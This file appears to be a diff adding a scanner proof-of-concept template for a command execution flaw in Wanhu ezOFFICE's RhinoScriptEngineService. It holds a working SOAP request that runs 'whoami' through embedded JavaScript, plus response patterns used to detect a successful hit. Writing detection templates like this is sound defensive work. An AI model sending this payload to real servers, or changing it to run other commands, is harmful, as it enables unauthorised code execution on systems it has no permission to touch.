@@ -1,0 +1,121 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0949
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: //defaultroot/services/./././RhinoScriptEngineService
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      SOAPAction: ""
+    PostData: |-
+      <?xml version='1.0' encoding='UTF-8'?>
+
+      <soapenv:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:jav="http://javascript.script.sun.com">
+
+      <soapenv:Body>
+
+      <eval xmlns="http://127.0.0.1:8080/services/scriptEngine">
+
+      <arg0 xmlns="">
+
+      <![CDATA[
+
+      try {
+
+      load("nashorn:Moziilla_compat.js");
+
+      } catch (e) {
+
+      }
+
+      importPackage(Packages.java.io);
+
+      importPackage(Packages.java.lang);
+
+      importPackage(Packages.java.util);
+
+      importPackage(Packages.java.net);
+
+
+
+      new URLClassLoader([new File('../server').toURL()]).loadClass('Test12').getConstructor([Class.forName("java.lang.String")]).newInstance(["whoami"]).toString()
+
+
+
+      ]]>
+
+      </arg0>
+
+      <arg1 xmlns="" xsi:type="urn:SimpleScriptContext" xmlns:urn="urn:beanservice">
+
+      </arg1>
+
+      </eval>
+
+      </soapenv:Body>
+
+      </soapenv:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入回显命令输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: "uid=\ngid=\nnt authority\\\nnt authority\\system\nnt-authority\nWindows IP Configuration\nEthernet adapter\nPPP adapter\nroot:x:0:0\nLinux version\ntotal \nDirectory of"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - wanhu
+Tags:
+  - rce
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户OA ezOffice RhinoScriptEngineService 命令执行漏洞
+    Description: |-
+      命令执行/代码执行漏洞就是服务器端没有对客户端用户输入的命令进行过滤，导致用户可以通过任意拼接系统命令，使服务器端成功执行任意系统命令。为什么客户端能直接对服务器执行命令呢，因为在服务器安装的web程序，web框架和web组件等外部程序有时候去需要调用执行命令的函数，所以如果没有对客户端用户输入的命令进行过滤，就会使得用户通过外部程序直接编写和执行系统的命令函数。
+      命令注入回显命令输出，响应命中任一命令输出特征（uid=/nt authority/ipconfig 等）即判定。
+      命令被禁用、输出被吞或接口需鉴权时漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="万户网络-ezOFFICE"
+  en:
+    Name: Wanhu Remote Command Execution (Echo)
+    Description: |-
+      Command injection echoing command output; any command-output signature (uid=/nt authority/ipconfig etc.) confirms it.
+      Misses when command execution is disabled or output is swallowed; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Wanhu
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
